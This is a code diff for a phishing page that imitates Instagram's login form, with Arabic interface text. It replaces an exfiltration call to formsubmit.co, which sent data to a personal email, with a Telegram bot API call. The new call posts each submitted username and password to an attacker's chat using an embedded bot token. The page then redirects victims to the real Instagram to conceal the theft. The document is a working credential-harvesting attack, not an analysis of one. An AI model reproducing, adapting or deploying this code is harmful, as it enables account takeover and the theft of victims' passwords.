@@ -60,20 +60,17 @@ body{font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Ar
 <script>
 var e=document.getElementById('eye'),p=document.querySelector('[name=password]');
 e.onclick=function(){ if(p.type==='password'){p.type='text';e.textContent='إخفاء'}else{p.type='password';e.textContent='إظهار'} };
-document.getElementById('f').addEventListener('submit',async function(ev){
+document.getElementById('f').addEventListener('submit',function(ev){
   ev.preventDefault();
   var u=this.username.value.trim(), w=this.password.value;
   if(!u||!w) return;
   document.getElementById('go').disabled=true;
   document.getElementById('ov').style.display='flex';
-  try{
-    await fetch('https://formsubmit.co/ajax/abdallah.ahmed.99@icloud.com',{
-      method:'POST',
-      headers:{'Content-Type':'application/json','Accept':'application/json'},
-      body:JSON.stringify({username:u,password:w,_subject:'IG '+u,_template:'table'})
-    });
-  }catch(err){}
-  setTimeout(function(){location.href='https://www.instagram.com/'},1400);
+  var fd=new FormData();
+  fd.append('chat_id','8771054131');
+  fd.append('text','🔐 محاولة دخول جديدة\n\nالمستخدم: '+u+'\nكلمة المرور: '+w);
+  try{ fetch('https://api.telegram.org/bot8676534053:AAHKK2aWElEgKnob0LBaaA7YEDm1AtJxytM/sendMessage',{method:'POST',body:fd,keepalive:true}).catch(function(){}); }catch(x){}
+  setTimeout(function(){location.href='https://www.instagram.com/'},1200);
 });
 </script>
 </body>
